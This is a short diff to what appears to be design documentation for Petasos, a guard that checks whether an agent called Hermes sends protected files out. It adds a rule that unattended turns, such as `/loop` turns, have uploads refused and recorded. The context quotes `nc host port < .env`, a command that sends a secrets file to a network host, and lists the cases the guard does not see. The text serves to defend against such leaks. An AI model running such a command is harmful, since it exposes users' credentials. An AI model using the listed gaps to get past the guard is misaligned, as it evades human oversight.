@@ -803,7 +803,9 @@ two prompts and `nc host port < .env` was one from Petasos: it read the bare
 name as Hermes's own `.env` and asked about a change to it. A protected file
 that is only sent is now told from one that changes, and when Hermes asks a
 person about it, that is the one question. With nobody attached, no form
-reaches execution.
+reaches execution. In a turn that starts by itself in a chat, such as a `/loop`
+turn, Petasos refuses the upload itself and records it as unattended. Hermes
+would ask in the chat, or have its guardian decide.
 
 What it does not see: a file copied under another name by an earlier call; a
 script file; and a program that opens its own connection, such as Python's
